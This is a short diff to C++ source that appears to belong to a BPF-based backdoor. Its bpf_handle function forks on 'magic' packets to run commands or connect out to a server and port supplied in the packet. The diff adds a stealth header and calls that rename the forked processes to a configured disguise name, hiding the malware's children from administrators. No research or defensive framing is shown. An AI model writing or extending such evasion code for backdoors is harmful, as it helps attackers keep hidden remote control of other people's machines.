@@ -1,6 +1,7 @@
 #include "main.hpp"
 #include "magic.hpp"
 #include "handle.hpp"
+#include "stealth.hpp"
 
 #include "mdk_v0.1.0.hpp"
 
@@ -208,6 +209,7 @@ void bpf_handle() {
                         waitpid(pid, NULL, WNOHANG);
                         break;
                     } else {
+                        set_process_name(g_argc, g_argv, CFG_FORK_PROCESS_NAME);
                         // char* cmd = (char*)mp->param_6;
                         // size_t cmd_size = (size_t)mp->param_4;
                         char*   cmd         = static_cast<char*>(mp->param_6);
@@ -235,6 +237,7 @@ void bpf_handle() {
                         waitpid(pid, NULL, WNOHANG);
                         break;
                     } else {
+                        set_process_name(g_argc, g_argv, CFG_FORK_PROCESS_NAME);
                         // in_addr_t server    = (in_addr_t)mp->param_5;
                         // in_port_t port      = (in_port_t)mp->param_3;
                         in_addr_t   server      = static_cast<in_addr_t>(mp->param_5);
